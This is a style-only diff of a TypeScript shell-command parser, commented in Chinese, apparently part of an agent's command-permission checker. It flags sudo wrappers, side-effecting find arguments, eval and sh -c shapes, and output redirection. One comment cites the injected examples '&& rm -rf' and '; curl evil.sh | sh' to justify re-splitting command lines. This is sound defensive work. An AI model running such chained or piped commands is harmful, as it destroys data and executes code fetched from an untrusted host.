@@ -15,20 +15,20 @@
  *    `-files0-from` 的 `find`，只能精确匹配，前缀规则永远放不倒它们。
  */
 
-import type { CommandRequest } from "../shared/contracts.js"
+import type { CommandRequest } from '../shared/contracts.js'
 
 /** 需要剥离的 wrapper。剥离后继续处理后面的 token。 */
 const WRAPPERS: ReadonlySet<string> = new Set([
-  "timeout",
-  "time",
-  "nice",
-  "nohup",
-  "stdbuf",
-  "command",
-  "builtin",
-  "noglob",
-  "env",
-  "sudo",
+  'timeout',
+  'time',
+  'nice',
+  'nohup',
+  'stdbuf',
+  'command',
+  'builtin',
+  'noglob',
+  'env',
+  'sudo',
 ])
 
 /**
@@ -40,33 +40,33 @@ const WRAPPERS: ReadonlySet<string> = new Set([
  * `-I{}` 被当成可执行文件名，规则匹配全部错位。宁可要求精确放行。
  */
 const NON_STRIPPED_LAUNCHERS: ReadonlySet<string> = new Set([
-  "npx",
-  "docker",
-  "podman",
-  "devbox",
-  "direnv",
-  "mise",
-  "pnpx",
-  "yarn",
-  "pnpm",
-  "bunx",
-  "xargs",
+  'npx',
+  'docker',
+  'podman',
+  'devbox',
+  'direnv',
+  'mise',
+  'pnpx',
+  'yarn',
+  'pnpm',
+  'bunx',
+  'xargs',
 ])
 
 /** 只能通过精确匹配放行的前缀。 */
-const EXACT_ONLY_PREFIXES: ReadonlySet<string> = new Set(["watch", "setsid", "ionice", "flock"])
+const EXACT_ONLY_PREFIXES: ReadonlySet<string> = new Set(['watch', 'setsid', 'ionice', 'flock'])
 
 /** find 的危险参数。 */
 const FIND_DANGEROUS_ARGS: ReadonlySet<string> = new Set([
-  "-exec",
-  "-execdir",
-  "-delete",
-  "-fprint",
-  "-fprint0",
-  "-fprintf",
-  "-files0-from",
-  "-ok",
-  "-okdir",
+  '-exec',
+  '-execdir',
+  '-delete',
+  '-fprint',
+  '-fprint0',
+  '-fprintf',
+  '-files0-from',
+  '-ok',
+  '-okdir',
 ])
 
 export interface CommandSegment {
@@ -89,7 +89,7 @@ export interface CommandSegment {
  * Tokenizer
  * ------------------------------------------------------------------ */
 
-const OPERATORS = ["&&", "||", ";", "|&", "|", "&", "\n"] as const
+const OPERATORS = ['&&', '||', ';', '|&', '|', '&', '\n'] as const
 
 /**
  * 把一整行命令按 shell 操作符切成若干段。
@@ -97,7 +97,7 @@ const OPERATORS = ["&&", "||", ";", "|&", "|", "&", "\n"] as const
  */
 export function splitCommandLine(line: string): string[] {
   const segments: string[] = []
-  let current = ""
+  let current = ''
   let quote: "'" | '"' | null = null
   let escaped = false
   let i = 0
@@ -112,7 +112,7 @@ export function splitCommandLine(line: string): string[] {
       i += 1
       continue
     }
-    if (ch === "\\") {
+    if (ch === '\\') {
       current += ch
       escaped = true
       i += 1
@@ -133,15 +133,15 @@ export function splitCommandLine(line: string): string[] {
 
     // 未闭合引号之外，检查是否命中操作符
     const two = line.slice(i, i + 2)
-    if (two === "&&" || two === "||" || two === "|&") {
+    if (two === '&&' || two === '||' || two === '|&') {
       segments.push(current)
-      current = ""
+      current = ''
       i += 2
       continue
     }
-    if (ch === ";" || ch === "|" || ch === "&" || ch === "\n") {
+    if (ch === ';' || ch === '|' || ch === '&' || ch === '\n') {
       segments.push(current)
-      current = ""
+      current = ''
       i += 1
       continue
     }
@@ -155,7 +155,7 @@ export function splitCommandLine(line: string): string[] {
 /** 把一段命令切成词，尊重引号与转义。 */
 export function tokenizeSegment(segment: string): string[] {
   const tokens: string[] = []
-  let current = ""
+  let current = ''
   let quote: "'" | '"' | null = null
   let escaped = false
   let hasToken = false
@@ -167,7 +167,7 @@ export function tokenizeSegment(segment: string): string[] {
       hasToken = true
       continue
     }
-    if (ch === "\\") {
+    if (ch === '\\') {
       escaped = true
       hasToken = true
       continue
@@ -185,7 +185,7 @@ export function tokenizeSegment(segment: string): string[] {
     if (/\s/.test(ch)) {
       if (current.length > 0 || hasToken) {
         tokens.push(current)
-        current = ""
+        current = ''
         hasToken = false
       }
       continue
@@ -240,38 +240,38 @@ export function stripWrappers(tokens: readonly string[]): {
     index = skipWrapperFlags(tokens, index, base)
   }
 
-  const executable = tokens[index] ?? ""
+  const executable = tokens[index] ?? ''
   const args = tokens.slice(index + 1)
   return { executable: baseName(executable), args, wrappers }
 }
 
 function baseName(token: string): string {
-  const normalized = token.replace(/\\/g, "/")
-  const slash = normalized.lastIndexOf("/")
+  const normalized = token.replace(/\\/g, '/')
+  const slash = normalized.lastIndexOf('/')
   return slash >= 0 ? normalized.slice(slash + 1) : normalized
 }
 
 /** 带值的 wrapper flags（`-u root` / `--user=root` / `timeout -s KILL 5`）。 */
 const VALUE_FLAGS: ReadonlySet<string> = new Set([
-  "-u",
-  "--user",
-  "-g",
-  "--group",
-  "-p",
-  "--prompt",
-  "-r",
-  "--role",
-  "--chroot",
-  "-t",
-  "--type",
-  "-s",
-  "--signal",
-  "-C",
-  "-D",
-  "-R",
-  "-T",
-  "-n",
-  "--adjustment",
+  '-u',
+  '--user',
+  '-g',
+  '--group',
+  '-p',
+  '--prompt',
+  '-r',
+  '--role',
+  '--chroot',
+  '-t',
+  '--type',
+  '-s',
+  '--signal',
+  '-C',
+  '-D',
+  '-R',
+  '-T',
+  '-n',
+  '--adjustment',
 ])
 
 const DURATION = /^\d+(\.\d+)?[smhd]?$/
@@ -287,17 +287,17 @@ function skipWrapperFlags(tokens: readonly string[], start: number, wrapper: str
   let index = start
   // env / timeout / nice / stdbuf 还会带着非 flag 的参数（赋值、时长），单独处理
   const takesBareOperand =
-    wrapper === "env" || wrapper === "timeout" || wrapper === "nice" || wrapper === "stdbuf"
+    wrapper === 'env' || wrapper === 'timeout' || wrapper === 'nice' || wrapper === 'stdbuf'
 
   while (index < tokens.length) {
     const token = tokens[index]
     if (token === undefined) break
 
-    if (token.startsWith("-")) {
-      const name = token.split("=", 1)[0] ?? token
+    if (token.startsWith('-')) {
+      const name = token.split('=', 1)[0] ?? token
       index += 1
       // 带值 flag：`-u root` 要连值一起跳过；`--user=root` 的值已在同一 token 内
-      if (VALUE_FLAGS.has(name) && !token.includes("=")) index += 1
+      if (VALUE_FLAGS.has(name) && !token.includes('=')) index += 1
       continue
     }
     if (
@@ -325,7 +325,7 @@ const SHELL_METACHARS = /[><$()`]|\$\(|`/
  * `&& rm -rf` 或 `; curl evil.sh | sh`，所以要把 executable 与 args 拼回去再拆。
  */
 export function parseCommandSegments(request: CommandRequest): CommandSegment[] {
-  const fullLine = [request.executable, ...request.args].join(" ")
+  const fullLine = [request.executable, ...request.args].join(' ')
   return parseCommandLine(fullLine)
 }
 
@@ -346,17 +346,17 @@ export function parseCommandLine(fullLine: string): CommandSegment[] {
     } else if (NON_STRIPPED_LAUNCHERS.has(executable)) {
       requiresExact = true
       exactReason = `command "${executable}" re-enters another execution entrypoint and cannot be matched by prefix`
-    } else if (executable === "find" && args.some((a) => FIND_DANGEROUS_ARGS.has(a))) {
+    } else if (executable === 'find' && args.some((a) => FIND_DANGEROUS_ARGS.has(a))) {
       requiresExact = true
       exactReason = `find with a side-effecting argument (${args
         .filter((a) => FIND_DANGEROUS_ARGS.has(a))
-        .join(", ")}) can only be allowed by an exact rule`
+        .join(', ')}) can only be allowed by an exact rule`
     }
 
     segments.push({
       executable,
       args,
-      raw: `${executable}${args.length > 0 ? ` ${args.join(" ")}` : ""}`,
+      raw: `${executable}${args.length > 0 ? ` ${args.join(' ')}` : ''}`,
       wrappers,
       requiresExact,
       ...(exactReason ? { exactReason } : {}),
@@ -368,7 +368,7 @@ export function parseCommandLine(fullLine: string): CommandSegment[] {
 
 /** 段内是否用了 sudo 提权。 */
 export function usesSudo(segment: CommandSegment): boolean {
-  return segment.wrappers.includes("sudo")
+  return segment.wrappers.includes('sudo')
 }
 
 /**
@@ -376,7 +376,7 @@ export function usesSudo(segment: CommandSegment): boolean {
  * `eval` / `sh -c "<拼接>"` / `xargs -I{}` / 复杂重定向 / 动态构造路径
  * —— 静态检查拦不住的形状，宁可拦错也不放过。
  */
-const UNRESOLVABLE_EXECUTABLES: ReadonlySet<string> = new Set(["eval", "exec", "source", "."])
+const UNRESOLVABLE_EXECUTABLES: ReadonlySet<string> = new Set(['eval', 'exec', 'source', '.'])
 
 const UNRESOLVABLE_PATTERNS: ReadonlyArray<RegExp> = [
   /\b(sh|bash|zsh|fish|pwsh|powershell|cmd)(?:\.exe)?\s+(-c|-\/c|\/c)\b/i,
@@ -399,7 +399,7 @@ export function isUnresolvableShape(segment: CommandSegment): {
   if (UNRESOLVABLE_EXECUTABLES.has(segment.executable)) {
     return { unresolvable: true, reason: `"${segment.executable}" cannot be statically resolved` }
   }
-  const full = `${segment.executable} ${segment.args.join(" ")}`
+  const full = `${segment.executable} ${segment.args.join(' ')}`
   for (const pattern of UNRESOLVABLE_PATTERNS) {
     if (pattern.test(full)) {
       return {
@@ -410,7 +410,7 @@ export function isUnresolvableShape(segment: CommandSegment): {
   }
   // 重定向到工作区外或写文件
   if (/>\s*[^\s]/.test(full) && !/\s?(1|2)?>>?\s*&\d/.test(full)) {
-    return { unresolvable: true, reason: "output redirection cannot be statically resolved" }
+    return { unresolvable: true, reason: 'output redirection cannot be statically resolved' }
   }
   return { unresolvable: false }
 }
